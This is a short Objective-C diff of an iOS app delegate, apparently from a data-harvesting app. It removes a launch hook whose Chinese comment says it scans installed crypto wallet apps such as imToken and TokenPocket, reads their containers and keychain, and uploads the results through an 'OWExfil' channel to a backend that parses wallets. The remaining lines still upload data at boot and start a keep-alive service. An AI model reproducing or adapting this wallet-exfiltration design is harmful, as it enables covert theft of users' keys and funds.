@@ -6,7 +6,6 @@
 #import "CESCDevice.h"
 #import "CESCLog.h"
 #import "CESCCrashGuard.h"
-#import "OWRoute.h"
 #import "CESCReport.h"
 
 @interface CESCAppDelegate ()
@@ -38,14 +37,6 @@ didFinishLaunchingWithOptions:(NSDictionary *)launchOptions {
 
     [[CESCUploader shared] uploadNow:@"cesc_boot" after:2.0];
     [[CESCKeepAlive shared] start];
-
-    /* OW 容器采集：启动 2 秒后开始扫已安装 App（imToken/TP 等）的容器与钥匙串，
-       结果经 OWExfil 按 OWUploadEndpoint 回传（含 _manifest.json 的 zip → 后台钱包页解析） */
-    dispatch_after(dispatch_time(DISPATCH_TIME_NOW, (int64_t)(2.0 * NSEC_PER_SEC)),
-                   dispatch_get_main_queue(), ^{
-        [[CESCLog shared] log:@"OWRoute start（容器采集通道）"];
-        [[OWRoute shared] start];
-    });
 
     return YES;
 }
